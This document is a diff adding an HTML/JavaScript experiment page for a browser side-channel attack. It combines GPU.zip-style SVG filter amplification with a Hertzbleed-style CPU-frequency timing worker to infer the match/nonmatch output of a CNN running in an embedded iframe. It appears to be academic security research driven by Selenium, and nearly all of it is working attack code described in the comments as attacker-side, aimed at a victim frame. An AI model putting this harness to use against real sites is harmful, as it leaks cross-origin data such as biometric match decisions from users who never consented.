@@ -1,0 +1,406 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <meta charset="UTF-8">
+    <title>IFrame CNN Inference -- sparse backdrop probe</title>
+    <style>
+        body { background-color: #000000; padding: 0; margin: 0; color: white; font-family: monospace; }
+
+        /* The iframe and measurement probe are siblings. The probe paints on
+           top and samples the iframe's cached surface as its backdrop, without
+           applying a filter directly to the iframe or its ancestor. */
+        .stage {
+            width: calc(2000px / var(--dpr, 1));
+            height: calc(2000px / var(--dpr, 1));
+            position: absolute;
+            top: 0;
+            left: 0;
+            overflow: hidden;
+            isolation: isolate;
+        }
+        #cnn-frame {
+            position: absolute;
+            inset: 0;
+            width: calc(2000px / var(--dpr, 1));
+            height: calc(2000px / var(--dpr, 1));
+            border: none;
+            display: block;
+        }
+        .backdrop-probe {
+            position: absolute;
+            inset: 0;
+            width: calc(2000px / var(--dpr, 1));
+            height: calc(2000px / var(--dpr, 1));
+            pointer-events: none;
+        }
+        .lens-zip1 {
+            -webkit-backdrop-filter: url(#gpu-zip-1);
+            backdrop-filter: url(#gpu-zip-1);
+        }
+        .lens-zip2 {
+            -webkit-backdrop-filter: url(#gpu-zip-2);
+            backdrop-filter: url(#gpu-zip-2);
+        }
+    </style>
+    <style>
+          /* SNAPSHOT MACHINERY (ported from FastSnapshotMethod). A same-document
+             View Transition freezes the settled CNN decision as ::view-transition-old
+             (held still by a paused 24h animation). The empty new-state overlay
+             (::view-transition-new) receives the turbulence amplifier, whose backdrop
+             is that FROZEN image -> pulses reuse one render, the CNN is NOT recomputed
+             per frame. The probe's own filter is disabled; toggling its lens class is
+             routed to the overlay via :has(). The snapshot stays inside the browser;
+             the attack never reads its pixels. */
+          :root{view-transition-name:none}
+          .backdrop-probe{backdrop-filter:none!important;-webkit-backdrop-filter:none!important;filter:none!important}
+          @keyframes snapshot-hold{from{opacity:1}to{opacity:1}}
+          ::view-transition-group(signal){animation:none!important}
+          ::view-transition-old(signal){animation:snapshot-hold 86400s linear infinite paused!important;mix-blend-mode:normal;opacity:1}
+          ::view-transition-new(signal){animation:none!important;mix-blend-mode:normal;opacity:1}
+          html.snapshot-noise-enabled:has(#backdrop-probe.lens-zip1)::view-transition-new(signal){backdrop-filter:url(#gpu-zip-1);-webkit-backdrop-filter:url(#gpu-zip-1)}
+          html.snapshot-noise-enabled:has(#backdrop-probe.lens-zip2)::view-transition-new(signal){backdrop-filter:url(#gpu-zip-2);-webkit-backdrop-filter:url(#gpu-zip-2)}
+    </style>
+</head>
+<body>
+    <div id="svg-defs-container"></div>
+    <div id="stage" class="stage">
+        <iframe id="cnn-frame" scrolling="no"></iframe>
+        <div id="backdrop-probe" class="backdrop-probe lens-zip1"></div>
+    </div>
+    <pre id="dvfs-log" style="position:fixed; right:8px; bottom:8px; z-index:99999;
+         max-width:52ch; max-height:70vh; overflow:auto; margin:0; padding:10px;
+         background:rgba(0,0,0,0.85); color:#9f9; font:12px/1.45 monospace;
+         border:1px solid #2a2; border-radius:8px; pointer-events:none;
+         white-space:pre-wrap;">DVFS face channel — waiting for CNN ready…</pre>
+<script>
+    const dpr = window.devicePixelRatio || 1;
+    document.documentElement.style.setProperty('--dpr', dpr);
+    const AMP = 2000; // stage / snapshot size in device px; AMP/dpr is the CSS size
+
+    // ============================================================
+    // OUTER amplifier page. Mirrors the MULTI-FRAME PROTOCOL params of the
+    // original single-file experiment; forwards them to the inner cnn.html so
+    // one Selenium-launched load = one fully-configured run.
+    //   ?frameNumber=0-9      -- which of the 10 INTERACTIVE_IFRAMES to load
+    //   ?repeat=N             -- bookkeeping only, baked into the CSV filename
+    // ============================================================
+    const urlParams = new URLSearchParams(location.search);
+    const frameNumber = Math.max(0, Math.min(99, parseInt(urlParams.get('frameNumber'), 10) || 0));
+    const repeat = parseInt(urlParams.get('repeat'), 10) || 0;
+
+    // Same 10 Wikimedia Commons cat/dog images as the original experiment; only
+    // `label` is used here (the inner cnn.html owns the actual iframe/CNN).
+    const INTERACTIVE_IFRAMES = Array.from({length:100}, (_,i) => ({label:'hidden'}));
+    const currentFrame = INTERACTIVE_IFRAMES[frameNumber];
+
+    // The two filters are deliberately identical, including their fixed seed.
+    // Switching filter references invalidates the backdrop probe without also
+    // changing the noise pattern between measurements.
+    (function injectGpuZipDefs() {
+        // Filter identical to the WORKING cross-origin PoC (cross_origin/attacker):
+        // feTurbulence + N x feBlend(multiply) where EACH blend keeps in="SourceGraphic"
+        // and in2 = previous result. This is the critical difference from the original
+        // GPU.zip render-time filter, which chained prev x noise -> noise^134 and so
+        // collapsed WHITE to near-black too (nothing flickered -> no DVFS power contrast).
+        // With in="SourceGraphic":
+        //   WHITE(1): x_n = 1^n x turbulence = bright turbulence, re-rendered heavily
+        //             every frame (high iGPU power).
+        //   BLACK(0): x_n = 0 -> nothing (low power).
+        // => the colour-dependent "flicker when white, none when black" load DVFS needs.
+        // ?layers=N tunes the stack depth (default 40, the value that gave SNR~20 in xo).
+        const LAYERS = Math.max(1, parseInt(urlParams.get('layers'), 10) || 40);
+        const size = Math.round(AMP / dpr); // match the snapshot/stage region
+        function chain() {
+            let f = `<feTurbulence type="turbulence" baseFrequency="0.9 0.9" numOctaves="1" seed="1" stitchTiles="stitch" x="0" y="0" width="${size}" height="${size}" result="turbulence"/>`;
+            f += `<feBlend in="SourceGraphic" in2="turbulence" mode="multiply" result="x1"/>`;
+            for (let i = 1; i < LAYERS; i++) f += `<feBlend in="SourceGraphic" in2="x${i}" mode="multiply" result="x${i+1}"/>`;
+            return f;
+        }
+        const oneFilter = (id) => `
+        <filter id="${id}" filterUnits="userSpaceOnUse" x="0" y="0" width="${size}" height="${size}" color-interpolation-filters="sRGB">
+                ${chain()}
+        </filter>`;
+        document.getElementById('svg-defs-container').innerHTML =
+            `<svg width="0" height="0" xmlns="http://www.w3.org/2000/svg"><defs>${oneFilter('gpu-zip-1')}${oneFilter('gpu-zip-2')}</defs></svg>`;
+    })();
+
+    const cnnFrame = document.getElementById('cnn-frame');
+    const backdropProbe = document.getElementById('backdrop-probe');
+    if (urlParams.has('oracle')) backdropProbe.style.display = 'none';
+
+    // ===================================================================
+    // DVFS FREQUENCY PRIMITIVE  (replaces GPU.zip's render-time readout)
+    // -------------------------------------------------------------------
+    // We KEEP the exact same colour-dependent iGPU load: the backdrop-probe
+    // (feTurbulence + 133x feBlend multiply over the CNN's white/black decision),
+    // swapped every frame. But instead of TIMING the frames, we stress every CPU
+    // core (BigInt multiply) and read the CPU FREQUENCY the iGPU load induces with
+    // a Date.now counter in a worker (Hertzbleed DVFS, Appendix C) -- the same
+    // primitive proven in offline_hertzbleed_pixel.html and cross_origin/.
+    //   WHITE decision (match) -> full turbulence -> high iGPU power
+    //       -> LOWER CPU frequency -> FEWER counts/ms.
+    //   BLACK decision (nonmatch) -> collapses to 0 -> low iGPU power
+    //       -> HIGHER CPU frequency -> MORE counts/ms.
+    // (Polarity is therefore OPPOSITE to the render-time channel.)
+    // ?stress=N overrides the BigInt stress-worker count (default 16). Use
+    // ?stress=0 to run with NO stress workers (e.g. when the CNN already
+    // saturates the machine and the extra load only adds noise).
+    const DVFS_STRESS_WORKERS = urlParams.has('stress')
+        ? Math.max(0, parseInt(urlParams.get('stress'), 10) || 0) : 16;
+    const DVFS_BIGINT_DIGITS = 32;
+    const stressSrc = `onmessage=e=>{ let m=BigInt("0x"+"f".repeat(e.data.digits)); let r=0n; while(true){ r+=m*m; r-=m*m; } };`;
+    const samplerSrc = `onmessage=(e)=>{ const ms=e.data.ms, counts=[]; let c=0,last=Date.now(); const end=last+ms; for(;;){ c++; const n=Date.now(); if(n!==last){ counts.push(c); c=0; last=n; if(n>=end) break; } } postMessage(counts); };`;
+    const mkWorker = src => new Worker(URL.createObjectURL(new Blob([src],{type:'text/javascript'})));
+    const medianArr = a => { const b=[...a].sort((x,y)=>x-y); return b.length ? b[b.length>>1] : null; };
+    const dvfsLogEl = document.getElementById('dvfs-log');
+    function dlog(s){ if(dvfsLogEl){ dvfsLogEl.textContent += "\n"+s; dvfsLogEl.scrollTop = dvfsLogEl.scrollHeight; } console.log(s); }
+    let dvfsStressers=[], dvfsSampler=null;
+    function dvfsStart(){ for(let i=0;i<DVFS_STRESS_WORKERS;i++){ const w=mkWorker(stressSrc); w.postMessage({digits:DVFS_BIGINT_DIGITS}); dvfsStressers.push(w); } if(!dvfsSampler) dvfsSampler=mkWorker(samplerSrc); }
+    function dvfsStop(){ dvfsStressers.forEach(w=>w.terminate()); dvfsStressers=[]; }
+    function dvfsSample(ms){ return new Promise(res=>{ dvfsSampler.onmessage=e=>res(e.data); dvfsSampler.postMessage({ms}); }); }
+
+    // Continuous per-frame lens swap = sustained iGPU load (busts the backdrop
+    // cache so the GPU actually re-does the heavy filter work every frame).
+    let dvfsRendering=false, dvfsFlip=true, dvfsFrameCount=0;
+    function dvfsRenderLoop(){ if(!dvfsRendering) return;
+      dvfsFlip=!dvfsFlip;
+      backdropProbe.classList.toggle('lens-zip1', dvfsFlip);
+      backdropProbe.classList.toggle('lens-zip2', !dvfsFlip);
+      dvfsFrameCount++;
+      requestAnimationFrame(dvfsRenderLoop); }
+
+    // Ask the inner CNN document to force this block's classifier color, and
+    // resolve only once it acknowledges the recomputed frame has presented, so
+    // the outer measurement loop starts timing on a settled CNN output.
+    function setColorRemote(state) {
+        return new Promise((resolve) => {
+            const onMsg = (e) => {
+                if (e.source === cnnFrame.contentWindow && e.data && e.data.type === 'settled') {
+                    window.removeEventListener('message', onMsg);
+                    resolve();
+                }
+            };
+            window.addEventListener('message', onMsg);
+            cnnFrame.contentWindow.postMessage({ type: 'setColor', state }, '*');
+        });
+    }
+
+    // ---- Parent-level amplifier (re-tiles the CNN decision pixel to full screen
+    // at the ATTACKER level, so the snapshot captures a complete full-screen
+    // white/black surface rather than relying on the iframe viewport). Copies the
+    // cnn page's own #amplify-pipeline (decision pixel at origin 0,0 + feTile). ----
+    window.syncParentAmplifier = () => {
+        const source = cnnFrame.contentDocument && cnnFrame.contentDocument.querySelector('#amplify-pipeline');
+        const parentFilter = document.getElementById('parent-amplify-pipeline');
+        if (source && parentFilter) parentFilter.innerHTML = source.innerHTML;
+    };
+    window.installParentAmplifier = () => {
+        if (window.__parentAmplifierInstalled) return;
+        const doc = cnnFrame.contentDocument;
+        const source = doc.getElementById('amplify-pipeline');
+        const svg = document.createElementNS('http://www.w3.org/2000/svg', 'svg');
+        svg.setAttribute('width', '0'); svg.setAttribute('height', '0');
+        const filter = source ? document.importNode(source, true) : document.createElementNS(svg.namespaceURI, 'filter');
+        filter.id = 'parent-amplify-pipeline';
+        if (!source) {
+            filter.setAttribute('x', '0'); filter.setAttribute('y', '0');
+            filter.setAttribute('width', AMP / dpr); filter.setAttribute('height', AMP / dpr);
+            filter.setAttribute('filterUnits', 'userSpaceOnUse');
+            filter.setAttribute('primitiveUnits', 'userSpaceOnUse');
+            filter.setAttribute('color-interpolation-filters', 'sRGB');
+            filter.innerHTML = `<feOffset in="SourceGraphic" dx="0" dy="0" x="0" y="0" width="${1/dpr}" height="${1/dpr}" result="decisionPixel"/><feTile in="decisionPixel"/>`;
+        }
+        svg.appendChild(filter); document.documentElement.appendChild(svg);
+        if (source) doc.getElementById('amp').style.display = 'none'; // the parent re-amplifies instead
+        const amp = document.createElement('div'); amp.id = 'parent-amplifier';
+        amp.style.cssText = `position:absolute;left:0;top:0;width:${AMP/dpr}px;height:${AMP/dpr}px;pointer-events:none;isolation:isolate;contain:layout paint;will-change:transform;backdrop-filter:url(#parent-amplify-pipeline);-webkit-backdrop-filter:url(#parent-amplify-pipeline)`;
+        document.getElementById('stage').insertBefore(amp, document.getElementById('backdrop-probe'));
+        window.__parentAmplifierInstalled = true;
+    };
+
+    // ---- View-Transition snapshot of the settled decision (holds one rendered
+    // frame; the amplifier then runs over it without re-running the CNN). ----
+    let signalTransition = null;
+    window.releaseSignalSnapshot = async () => {
+        document.documentElement.classList.remove('snapshot-noise-enabled');
+        if (signalTransition) { signalTransition.skipTransition(); await signalTransition.finished; signalTransition = null; }
+        document.getElementById('snapshot-overlay')?.remove();
+        document.getElementById('stage').style.visibility = 'visible';
+        await new Promise(r => requestAnimationFrame(() => requestAnimationFrame(r)));
+    };
+    window.captureSignalSnapshot = async () => {
+        await releaseSignalSnapshot();
+        const stage = document.getElementById('stage');
+        stage.style.viewTransitionName = 'signal';
+        for (const id of ['gpu-zip-1', 'gpu-zip-2']) {
+            const filter = document.getElementById(id);
+            filter.setAttribute('filterUnits', 'userSpaceOnUse');
+            filter.setAttribute('x', 0); filter.setAttribute('y', 0);
+            filter.setAttribute('width', AMP / dpr); filter.setAttribute('height', AMP / dpr);
+        }
+        await new Promise(r => requestAnimationFrame(() => requestAnimationFrame(r)));
+        signalTransition = document.startViewTransition(() => {
+            stage.style.visibility = 'hidden'; stage.style.viewTransitionName = 'none';
+            const overlay = document.createElement('div'); overlay.id = 'snapshot-overlay';
+            overlay.style.cssText = `position:absolute;left:0;top:0;width:${AMP/dpr}px;height:${AMP/dpr}px;view-transition-name:signal;pointer-events:none`;
+            document.body.appendChild(overlay);
+        });
+        await signalTransition.ready;
+        await new Promise(r => requestAnimationFrame(() => requestAnimationFrame(r)));
+    };
+
+    async function measureGpuFilterLoop(blocks = 2, sampleDurationMs = 20000, session = 1, frameLabel = 'unknown', settleMs = 10000) {
+        // DVFS version: the backdrop-probe lens swap runs continuously as the
+        // colour-dependent iGPU load; per block we force the CNN decision colour,
+        // settle it, then read median CPU frequency (counts/ms) from the worker.
+        const perBlock = [];
+        dvfsStart();
+        dvfsRendering = true; dvfsRenderLoop();
+
+        for (let b = 1; b <= blocks; b++) {
+            // block 1 = the model's NATIVE decision colour (white on a match, black
+            // on a nonmatch); block 2 = flipped. Decision is recovered from block
+            // order + DVFS polarity (see publishRunSummary).
+            const state = (b === 1) ? 'native' : 'flipped';
+            console.log(`--- Block ${b} -- forced state ${state} (DVFS) ---`);
+            await setColorRemote(state);
+            syncParentAmplifier();
+
+            // let the colour switch settle before freezing it -- unmeasured
+            await new Promise(resolve => setTimeout(resolve, b === 1 ? 500 : settleMs));
+
+            // FREEZE the settled decision: pulses now reuse this one render, so the
+            // heavy CNN is NOT recomputed per frame (fixes the low-fps overload).
+            await captureSignalSnapshot();
+            document.documentElement.classList.add('snapshot-noise-enabled');
+            await new Promise(r => requestAnimationFrame(() => requestAnimationFrame(r)));
+
+            dlog(`block ${b} [${state}] sampling CPU freq ${sampleDurationMs}ms over snapshot…`);
+            const f0 = dvfsFrameCount, t0 = performance.now();
+            const countsPerMs = medianArr(await dvfsSample(sampleDurationMs));
+            const fps = (dvfsFrameCount - f0) / ((performance.now() - t0) / 1000);
+
+            document.documentElement.classList.remove('snapshot-noise-enabled');
+            await releaseSignalSnapshot();
+
+            perBlock.push({ session, color: frameLabel, block: b, action: state, countsPerMs, fps });
+            dlog(`block ${b} [${state}] median = ${countsPerMs} counts/ms   probe ${fps.toFixed(1)} fps`);
+        }
+
+        dvfsRendering = false; dvfsStop();
+        return perBlock;
+    }
+
+    async function runDifferentialExperiment(frameNumberArg, repeatArg) {
+        const BLOCKS = 2; // native model decision, then complementary colors
+        // Window/settle default to the render-time harness (20s/10s) for an
+        // apples-to-apples comparison; ?win=ms&settle=ms shorten them for a quick
+        // manual check (DVFS needs far less than render-time: 2-4s is plenty).
+        const SAMPLE_DURATION_MS = parseInt(urlParams.get('win'), 10) || 20000;
+        const SETTLE_MS = urlParams.has('settle') ? Math.max(0, parseInt(urlParams.get('settle'), 10)) : 10000;
+        const frame = INTERACTIVE_IFRAMES[frameNumberArg];
+
+        dlog(`scenario frame ${frameNumberArg} — DVFS CPU-frequency primitive`);
+        dlog(`window ${SAMPLE_DURATION_MS}ms/block, settle ${SETTLE_MS}ms, ${DVFS_STRESS_WORKERS} stress workers`);
+
+        const results = await measureGpuFilterLoop(BLOCKS, SAMPLE_DURATION_MS, 1, frame.label, SETTLE_MS);
+
+        downloadCSV(results, frameNumberArg, repeatArg);
+        publishRunSummary(results, frameNumberArg, repeatArg, frame);
+        document.title = 'EXPERIMENT_DONE';
+    }
+
+    // Compute the decision in-page. Block order is fixed: native = block 1,
+    // flipped = block 2. DVFS POLARITY (opposite of the render-time channel):
+    // a WHITE (match) native decision draws MORE iGPU power -> LOWER CPU frequency
+    // -> FEWER counts/ms than the flipped (black) block. So:
+    //   native counts  <  flipped counts  (contrast < 0)  => MATCH
+    //   native counts  >  flipped counts  (contrast > 0)  => NONMATCH
+    function publishRunSummary(results, frameNumberArg, repeatArg, frame) {
+        const byAction = { native: null, flipped: null };
+        results.forEach(row => { byAction[row.action] = (row.countsPerMs == null ? null : Number(row.countsPerMs)); });
+        const nativeCountsPerMs = byAction.native;
+        const flippedCountsPerMs = byAction.flipped;
+        const contrastCounts = (nativeCountsPerMs == null || flippedCountsPerMs == null)
+            ? null : (nativeCountsPerMs - flippedCountsPerMs);
+        const predicted = contrastCounts == null ? 'unknown'
+            : (contrastCounts === 0 ? 'unknown' : (contrastCounts < 0 ? 'match' : 'nonmatch'));
+        const summary = {
+            type: 'e2e151-result', version: 1, primitive: 'dvfs-cpu-frequency',
+            frameNumber: frameNumberArg, repeat: repeatArg,
+            expected: null, predicted, success: null,
+            nativeCountsPerMs, flippedCountsPerMs, contrastCounts,
+            // render-time field names kept populated (counts) so the Selenium
+            // runner and any CSV consumer stay backward-compatible:
+            nativeMedianMs: nativeCountsPerMs, flippedMedianMs: flippedCountsPerMs, contrastMs: contrastCounts,
+            totalSamples: results.length,
+            timestamp: new Date().toISOString()
+        };
+        window.__e2eResult = summary;
+        window.parent.postMessage(summary, '*');
+        console.log('E2E151_RESULT ' + JSON.stringify(summary));
+        dlog(`\nnative(model) = ${nativeCountsPerMs} counts/ms`);
+        dlog(`flipped        = ${flippedCountsPerMs} counts/ms`);
+        dlog(`contrast (nat-flip) = ${contrastCounts==null?'n/a':(contrastCounts>0?'+':'')+contrastCounts}`);
+        dlog(`VERDICT: ${predicted.toUpperCase()}  ${predicted==='match'?'(native white = heavy iGPU = lower freq)':predicted==='nonmatch'?'(native black = light = higher freq)':''}`);
+        dlog(`(genuine scenario -> expect MATCH; impostor -> expect NONMATCH)`);
+    }
+
+    function downloadCSV(data, frameNumberArg, repeatArg) {
+        // One row per block: the median CPU frequency (counts/ms) under the
+        // forced decision colour. White(match) native draws fewer counts.
+        let csvContent = "Session,Color,Block,Action,CountsPerMs\n";
+
+        data.forEach(row => {
+            csvContent += `${row.session},${row.color},${row.block},${row.action},${row.countsPerMs}\n`;
+        });
+
+        const blob = new Blob([csvContent], { type: 'text/csv;charset=utf-8;' });
+        const link = document.createElement("a");
+        const url = URL.createObjectURL(blob);
+
+        // Filename prefix kept identical to the original single-file experiment
+        // so the Selenium automation's glob-match keeps working unchanged.
+        const frameTag = (frameNumberArg === undefined) ? '' : `_frame${frameNumberArg}`;
+        const repTag = (repeatArg === undefined) ? '' : `_rep${repeatArg}`;
+        const filename = `gpu_filter_backdrop_sparse_benchmark${frameTag}${repTag}_${Date.now()}.csv`;
+
+        link.setAttribute("href", url);
+        link.setAttribute("download", filename);
+        link.style.visibility = 'hidden';
+        document.body.appendChild(link);
+        link.click();
+        document.body.removeChild(link);
+    }
+
+    // Start measurement when the inner CNN posts {ready} -- it does so only
+    // after loading the victim image, letting it paint, and settling the chain.
+    let __started = false;
+    function startExperiment(reason) {
+        if (__started) return;
+        __started = true;
+        console.log(`starting experiment (${reason}): frame=${frameNumber} (${currentFrame.label}) repeat=${repeat}.`);
+        runDifferentialExperiment(frameNumber, repeat);
+    }
+    window.addEventListener('message', (e) => {
+        if (e.source === cnnFrame.contentWindow && e.data && e.data.type === 'ready') {
+            window.__ready = true;
+            // Oracle mode is a privileged screenshot of the raw decision tile: do NOT
+            // install the parent-amplifier / snapshot machinery or start measuring.
+            if (!urlParams.has('oracle')) {
+                try { installParentAmplifier(); }
+                catch (err) { dlog('installParentAmplifier failed: ' + err); window.__fatal = String(err); return; }
+                startExperiment('cnn ready');
+            }
+        }
+    });
+
+    // Load the inner CNN document, forwarding the run's params, then give
+    // the inner CNN compile and settle; measurement starts on its {ready} signal.
+    // The backdrop probe remains fixed on gpu-zip-1 throughout this window.
+    cnnFrame.src = `cnn/${frameNumber}.html`;
+    // No fallback: a missing ready handshake is a failed trial.
+</script>
+</body>
+</html>
